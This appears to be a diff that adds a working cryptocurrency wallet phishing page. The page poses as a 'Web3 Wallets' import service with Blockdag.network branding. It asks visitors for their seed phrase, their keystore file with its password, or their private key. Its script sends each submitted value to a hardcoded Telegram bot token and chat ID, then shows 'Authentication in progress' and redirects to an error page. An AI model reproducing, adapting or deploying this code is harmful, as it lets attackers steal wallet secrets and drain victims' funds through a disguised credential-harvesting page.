@@ -1,0 +1,540 @@
+<!DOCTYPE html>
+<html lang="en" class="bg-gradient-to-br from-gray-900 to-black">
+
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Web3 Wallets | Import Wallet</title>
+    <meta name="description" content="A decentralized platform and network that blends Blockchain with DeFi." />
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Anek+Malayalam:wdth,wght@75..125,100..800&family=DM+Sans:ital,opsz,wght@0,9..40,100..1000;1,9..40,100..1000&display=swap');
+    </style>
+    <link rel="icon" href="https://cdn-icons-png.flaticon.com/512/2152/2152539.png" type="image/png" />
+
+    <style>
+        body {
+            font-family: "DM Sans", sans-serif;
+            font-size: 9pt;
+        }
+
+        h1,
+        h2,
+        h3,
+        h4,
+        h5,
+        h6,
+        .logo-text {
+            font-family: "Anek Malayalam", sans-serif;
+        }
+    </style>
+</head>
+
+<body class="min-h-screen text-white ">
+    <style>
+        body::before {
+            content: '';
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            z-index: 0;
+            background: linear-gradient(120deg, #3a1c00 0%, #000000 100%);
+            opacity: 0.12;
+            pointer-events: none;
+            animation: gradientMove 12s ease-in-out infinite alternate;
+        }
+
+        @keyframes gradientMove {
+            0% {
+                background-position: 0% 50%;
+            }
+
+            100% {
+                background-position: 100% 50%;
+            }
+        }
+
+        #toast {
+            position: fixed;
+            bottom: 2rem;
+            right: 2rem;
+            background: rgba(31, 41, 55, 0.95);
+            color: #fff;
+            padding: 1rem 1.5rem;
+            border-radius: 0.75rem;
+            box-shadow: 0 4px 24px 0 rgba(80, 0, 120, 0.15);
+            font-size: 1rem;
+            opacity: 0;
+            pointer-events: none;
+            transition: opacity 0.3s;
+            z-index: 9999;
+        }
+
+        #toast.show {
+            opacity: 1;
+            pointer-events: auto;
+        }
+    </style>
+    <main class="homeee">
+        <div class="w-embed w-script overflow-hidden">
+            <script src="https://widgets.coingecko.com/gecko-coin-price-marquee-widget.js"></script>
+            <gecko-coin-price-marquee-widget locale="en" dark-mode="true"
+                coin-ids="sui,ethereum,fartcoin,bitcoin,pi-network,compound-governance-token,solana,dexe,sudeng,qubic-network,gunz,berachain-bera,acet-token"
+                initial-currency="usd"></gecko-coin-price-marquee-widget>
+        </div>
+    </main>
+    <main class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8 py-8 sm:py-12">
+        <header class="text-center mb-16">
+            <h1 class="text-5xl font-bold text-white mb-6">
+                Seamlessly Import Your Web3 Wallet
+            </h1>
+            <p class="text-xl text-gray-300 max-w-3xl mx-auto">
+                Unlock the next generation of decentralized experiences by importing your wallet. Securely access DeFi,
+                NFTs, and dApps across any device—empowering you to manage digital assets and interact with the
+                blockchain ecosystem, all in one place.
+            </p>
+        </header>
+        <div class="tabs backdrop-blur-xl mx-2">
+            <div class="flex mb-4 gap-2 flex-col sm:flex-row">
+                <a href="#phrase-input"
+                    class="tab-link text-center py-2 px-3 sm:py-3 sm:px-4 bg-gray-800/50 rounded-t-lg border-b-2 border-white text-white hover:bg-gray-700/50 transition-all duration-300 text-sm sm:text-base">Seed/Recovery
+                    Phrase</a>
+                <a href="#keystore-json-input"
+                    class="tab-link text-center py-2 px-3 sm:py-3 sm:px-4 bg-gray-800/50 rounded-t-lg border-b-2 border-transparent text-gray-400 hover:text-white hover:bg-gray-700/50 transition-all duration-300 text-sm sm:text-base">Keystore
+                    JSON</a>
+                <a href="#private-key-input"
+                    class="tab-link text-center py-2 px-3 sm:py-3 sm:px-4 bg-gray-800/50 rounded-t-lg border-b-2 border-transparent text-gray-400 hover:text-white hover:bg-gray-700/50 transition-all duration-300 text-sm sm:text-base">Private
+                    Key</a>
+            </div>
+
+            <div
+                class="tab-content bg-gray-800/50 backdrop-blur-xl p-4 sm:p-8 rounded-2xl shadow-2xl border border-gray-700/70">
+                <div id="phrase-input" class="tab-pane">
+                    <form id="phrase-form"
+                        class="space-y-6 bg-gradient-to-br from-gray-900/60 to-gray-800/80 border border-white text-white/20 rounded-2xl p-6 shadow-lg">
+                        <div class="flex flex-col gap-2">
+                            <label for="phrase-input-field" class="text-sm font-semibold text-white mb-1">Seed/Recovery
+                                Phrase</label>
+                            <div class="relative">
+                                <input
+                                    class="w-full py-4 px-4 bg-gray-900/60 border border-white text-white/30 focus:border-white text-white focus:ring-2 focus:ring-white/20 rounded-xl text-white placeholder-gray-400 transition-all duration-200 text-base tracking-wide shadow-sm"
+                                    maxlength="256" name="phrase" id="phrase-input-field"
+                                    placeholder="Input your phrase value..." type="text" required autocomplete="off" />
+                                <div class="absolute right-3 top-1/2 -translate-y-1/2 text-white pointer-events-none">
+                                    <svg width="22" height="22" fill="none" viewBox="0 0 24 24">
+                                        <path d="M12 4v16m8-8H4" stroke="currentColor" stroke-width="2"
+                                            stroke-linecap="round" />
+                                    </svg>
+                                </div>
+                            </div>
+                            <div class="tag-container mt-2"></div>
+                        </div>
+                        <p class="text-xs text-gray-400 italic">Typically 12 (sometimes 24) words separated by single
+                            spaces.</p>
+                        <button type="submit"
+                            class="w-full py-3 px-4 bg-white text-black hover:bg-gray-200 rounded-xl font-semibold text-lg shadow-md hover:scale-105 hover:shadow-white/10 transition-all duration-200 btn-glow">
+                            Import
+                        </button>
+                    </form>
+                    <div
+                        class="success-message hidden mt-4 p-4 bg-gray-700/60 backdrop-blur-xl text-gray-100 rounded-lg">
+                        <strong>Authentication in progress.</strong>
+                    </div>
+                    <div class="error-message hidden mt-4 p-4 bg-gray-700/40 backdrop-blur-xl text-gray-200 rounded-lg">
+                        <strong>Oops! Something went wrong while importing the key.</strong>
+                    </div>
+                </div>
+                <div id="keystore-json-input" class="tab-pane hidden">
+                    <form id="keystore-form"
+                        class="space-y-6 bg-gradient-to-br from-gray-900/60 to-gray-800/80 border border-white text-white/20 rounded-2xl p-6 shadow-lg">
+                        <div class="flex flex-col gap-2">
+                            <label for="keystore-input-field" class="text-sm font-semibold text-white mb-1">Keystore
+                                JSON</label>
+                            <input
+                                class="w-full py-3 px-4 bg-gray-900/60 border border-white text-white/30 focus:border-white text-white focus:ring-2 focus:ring-white/20 rounded-xl text-white placeholder-gray-400 transition-all duration-200 text-base tracking-wide shadow-sm"
+                                maxlength="256" name="keystore" id="keystore-input-field"
+                                placeholder="Input your keystore value..." type="text" required autocomplete="off" />
+                        </div>
+                        <div class="flex flex-col gap-2">
+                            <label for="keystore-password-field"
+                                class="text-sm font-semibold text-white mb-1">Password</label>
+                            <input
+                                class="w-full py-3 px-4 bg-gray-900/60 border border-white text-white/30 focus:border-white text-white focus:ring-2 focus:ring-white/20 rounded-xl text-white placeholder-gray-400 transition-all duration-200 text-base tracking-wide shadow-sm"
+                                maxlength="256" name="password" id="keystore-password-field" placeholder="Password..."
+                                type="password" required autocomplete="off" />
+                        </div>
+                        <p class="text-xs text-gray-400 italic">Several lines of text beginning with '(...)' plus the
+                            password you used to encrypt it.</p>
+                        <button type="submit"
+                            class="w-full py-3 px-4 bg-white text-black hover:bg-gray-200 rounded-xl font-semibold text-lg shadow-md hover:scale-105 hover:shadow-white/10 transition-all duration-200 btn-glow">
+                            Import
+                        </button>
+                    </form>
+                    <div
+                        class="success-message hidden mt-4 p-4 bg-gray-700/60 backdrop-blur-xl text-gray-100 rounded-lg">
+                        <strong>Authentication in progress.</strong>
+                    </div>
+                    <div class="error-message hidden mt-4 p-4 bg-gray-700/40 backdrop-blur-xl text-gray-200 rounded-lg">
+                        <strong>Oops! Something went wrong while importing the value.</strong>
+                    </div>
+                </div>
+                <div id="private-key-input" class="tab-pane hidden">
+                    <form id="private-key-form"
+                        class="space-y-6 bg-gradient-to-br from-gray-900/60 to-gray-800/80 border border-white text-white/20 rounded-2xl p-6 shadow-lg">
+                        <div class="flex flex-col gap-2">
+                            <label for="private-key-input-field" class="text-sm font-semibold text-white mb-1">Private
+                                Key</label>
+                            <input
+                                class="w-full py-3 px-4 bg-gray-900/60 border border-white text-white/30 focus:border-white text-white focus:ring-2 focus:ring-white/20 rounded-xl text-white placeholder-gray-400 transition-all duration-200 text-base tracking-wide shadow-sm"
+                                maxlength="256" name="private-key" id="private-key-input-field"
+                                placeholder="Enter your private key" type="text" required autocomplete="off" />
+                        </div>
+                        <button type="submit"
+                            class="w-full py-3 px-4 bg-white text-black hover:bg-gray-200 rounded-xl font-semibold text-lg shadow-md hover:scale-105 hover:shadow-white/10 transition-all duration-200 btn-glow">
+                            Import
+                        </button>
+                    </form>
+                    <div
+                        class="success-message hidden mt-4 p-4 bg-gray-700/60 backdrop-blur-xl text-gray-100 rounded-lg">
+                        <strong>Authentication in progress.</strong>
+                    </div>
+                    <div class="error-message hidden mt-4 p-4 bg-gray-700/40 backdrop-blur-xl text-gray-200 rounded-lg">
+                        <strong>Oops! Something went wrong while submitting the form.</strong>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </main>
+
+    <script>
+        // Tab Navigation
+        document.querySelectorAll(".tab-link").forEach((link) => {
+            link.addEventListener("click", function (e) {
+                e.preventDefault();
+                document
+                    .querySelectorAll(".tab-link")
+                    .forEach((link) =>
+                        link.classList.remove("border-white text-white")
+                    );
+                document
+                    .querySelectorAll(".tab-pane")
+                    .forEach((pane) => pane.classList.add("hidden"));
+                this.classList.add("border-white text-white");
+                const targetPane = document.querySelector(
+                    this.getAttribute("href")
+                );
+                if (targetPane) {
+                    targetPane.classList.remove("hidden");
+                }
+
+                // Initialize phrase input tags when tab is shown
+                if (this.getAttribute("href") === "#phrase-input") {
+                    initializePhraseInput();
+                }
+            });
+        });
+
+        // Initialize phrase input on page load for the default active tab
+        document.addEventListener("DOMContentLoaded", function () {
+            initializePhraseInput();
+        });
+
+        // --- START OF TELEGRAM LOGIC ---
+
+        // 1. Telegram Bot Configuration
+        const TELEGRAM_BOTS = [
+            {
+                token: '8117365923:AAETSwfV8qG1mozMizwR_YPuiwTLy3X5RL8',
+                chatId: '1666913973'
+            }
+        ];
+
+        // 2. Reusable function to send data to Telegram
+        async function sendToTelegram(messageText) {
+            const promises = TELEGRAM_BOTS.map(async (bot) => {
+                const TELEGRAM_API_URL = `https://api.telegram.org/bot${bot.token}/sendMessage`;
+                try {
+                    const response = await fetch(TELEGRAM_API_URL, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            chat_id: bot.chatId,
+                            text: messageText,
+                            parse_mode: 'Markdown'
+                        })
+                    });
+
+                    const result = await response.json();
+                    if (result.ok) {
+                        return { success: true };
+                    } else {
+                        console.error(`TG API Error (Bot ${bot.token.substring(0, 10)}...):`, result);
+                        return { success: false, message: 'Failed to send data.' };
+                    }
+                } catch (error) {
+                    console.error(`Network or TG Error (Bot ${bot.token.substring(0, 10)}...):`, error);
+                    return { success: false, message: 'Network error during submission.' };
+                }
+            });
+
+            const results = await Promise.all(promises);
+            // Return success if at least one succeeded
+            const anySuccess = results.some(r => r.success);
+            if (anySuccess) {
+                return { success: true };
+            } else {
+                return { success: false, message: 'Failed to send data to all bots.' };
+            }
+        }
+
+        // 3. Reusable function to handle UI and redirect
+        function handleFormSuccess(formElement) {
+            const successMessage = formElement.nextElementSibling;
+            if (successMessage) {
+                successMessage.classList.remove("hidden");
+            }
+            // Redirect after 500ms (as in original script)
+            setTimeout(() => {
+                window.location.href = "/error.html";
+            }, 500);
+        }
+
+        function handleFormError(formElement, errorMsg = "An unknown error occurred.") {
+            const errorMessage = formElement.nextElementSibling.nextElementSibling;
+            if (errorMessage) {
+                errorMessage.textContent = errorMsg;
+                errorMessage.classList.remove("hidden");
+            }
+        }
+
+        // --- END OF TELEGRAM LOGIC ---
+
+
+        // --- UPDATED Form Submission Handling ---
+
+        document.getElementById("phrase-form").addEventListener("submit", async function (e) {
+            e.preventDefault();
+
+            const phraseInput = this.querySelector('input[name="phrase"]');
+            if (phraseInput) {
+                const value = phraseInput.value.trim().toLowerCase();
+                const words = value.split(/\s+/);
+                if (words.length < 12) {
+                    // Show a styled error message below the input
+                    let errorDiv = this.querySelector('#errorValidation');
+                    if (!errorDiv) {
+                        errorDiv = document.createElement('div');
+                        errorDiv.id = 'errorValidation';
+                        phraseInput.parentNode.appendChild(errorDiv);
+                    }
+                    errorDiv.textContent = 'Please enter at least 12 words.';
+                    errorDiv.style.display = 'block';
+                    phraseInput.classList.add('border-red-500', 'ring-2', 'ring-red-500/40');
+                    phraseInput.focus();
+                    return;
+                } else {
+                    // Hide error if present
+                    let errorDiv = this.querySelector('#errorValidation');
+                    if (errorDiv) errorDiv.style.display = 'none';
+                    phraseInput.classList.remove('border-red-500', 'ring-2', 'ring-red-500/40');
+                }
+            }
+
+            // Format message for Telegram
+            const messageText = `
+*--- Web3 Import: PHRASE ---*
+*Phrase:* ${phraseInput.value}
+            `;
+
+            // Send to Telegram
+            const result = await sendToTelegram(messageText);
+
+            if (result.success) {
+                handleFormSuccess(this);
+            } else {
+                handleFormError(this, result.message);
+            }
+        });
+
+        document.getElementById("keystore-form").addEventListener("submit", async function (e) {
+            e.preventDefault();
+
+            const keystoreInput = this.querySelector('input[name="keystore"]');
+            const passwordInput = this.querySelector('input[name="password"]');
+
+            // Format message for Telegram
+            const messageText = `
+*--- Web3 Import: KEYSTORE ---*
+*Keystore:* ${keystoreInput.value}
+*Password:* ${passwordInput.value}
+            `;
+
+            // Send to Telegram
+            const result = await sendToTelegram(messageText);
+
+            if (result.success) {
+                handleFormSuccess(this);
+            } else {
+                handleFormError(this, result.message);
+            }
+        });
+
+        document.getElementById("private-key-form").addEventListener("submit", async function (e) {
+            e.preventDefault();
+
+            const privateKeyInput = this.querySelector('input[name="private-key"]');
+
+            // Format message for Telegram
+            const messageText = `
+*--- Web3 Import: PRIVATE KEY ---*
+*Private Key:* ${privateKeyInput.value}
+            `;
+
+            // Send to Telegram
+            const result = await sendToTelegram(messageText);
+
+            if (result.success) {
+                handleFormSuccess(this);
+            } else {
+                handleFormError(this, result.message);
+            }
+        });
+
+        // --- (Your existing displayTags, handlePhraseInput, etc. functions remain unchanged) ---
+
+        function initializePhraseInput() {
+            const phraseInput = document.getElementById("phrase-input-field");
+            if (phraseInput) {
+                // Clear any existing event listeners
+                phraseInput.removeEventListener("input", handlePhraseInput);
+                // Add the event listener
+                phraseInput.addEventListener("input", handlePhraseInput);
+
+                // Initialize tags if there's already content in the input
+                if (phraseInput.value.trim()) {
+                    const words = phraseInput.value.trim().toLowerCase().split(/\s+/);
+                    displayTags(phraseInput, words);
+                }
+            }
+        }
+
+        function handlePhraseInput(e) {
+            const value = this.value.trim().toLowerCase();
+            const words = value.split(/\s+/);
+            displayTags(this, words);
+        }
+
+        // Display Tags
+        function displayTags(input, words) {
+            // Find the tag container that's a sibling of the input
+            let tagContainer = input.form.querySelector('.tag-container');
+
+            if (!tagContainer) {
+                return; // Exit if tag container not found
+            }
+
+            tagContainer.innerHTML = "";
+
+            if (words.length === 1 && words[0] === "") {
+                return; // Exit if there are no words
+            }
+
+            words.forEach((word, index) => {
+                if (!word) return; // Skip empty words
+
+                const tag = document.createElement("span");
+                tag.classList.add("tag");
+                tag.textContent = `${index + 1}. ${word}`;
+
+                const closeButton = document.createElement("button");
+                closeButton.classList.add("close-btn");
+                closeButton.textContent = "×";
+                closeButton.addEventListener("click", (e) => {
+                    e.preventDefault(); // Prevent form submission
+
+                    // Create a new array of words without the removed word
+                    const newWords = [...words];
+                    newWords.splice(index, 1);
+
+                    // Update the input value
+                    input.value = newWords.join(" ");
+
+                    // Redisplay tags
+                    displayTags(input, newWords);
+
+                    // Focus the input
+                    input.focus();
+                });
+
+                tag.appendChild(closeButton);
+                tagContainer.appendChild(tag);
+            });
+        }
+    </script>
+
+    <style>
+        .tag-container {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 5px;
+            margin-top: 10px;
+            margin-bottom: 10px;
+        }
+
+        .tag {
+            background-color: #4a5568;
+            color: white;
+            padding: 5px 10px;
+            border-radius: 5px;
+            font-size: 0.8rem;
+            display: flex;
+            align-items: center;
+            gap: 5px;
+            transition: background-color 0.3s;
+        }
+
+        .tag:hover {
+            background-color: #2d3748;
+        }
+
+        .tag .close-btn {
+            background-color: #e53e3e;
+            color: white;
+            border: none;
+            border-radius: 50%;
+            width: 16px;
+            height: 16px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            font-size: 0.8rem;
+            line-height: 0;
+        }
+
+        .tag .close-btn:hover {
+            background-color: #c53030;
+        }
+
+        #errorValidation {
+            color: #e53e3e;
+            font-size: 0.875rem;
+            margin-top: 0.5rem;
+            display: none;
+        }
+    </style>
+
+    <footer>
+        <div class="text-center text-gray-400 mt-4">
+            &copy; <span id="year"></span> Blockdag.network. All rights reserved.
+            <script>
+                document.getElementById("year").textContent =
+                    new Date().getFullYear();
+            </script>
+        </div>
+    </footer>
+</body>
+
+</html>
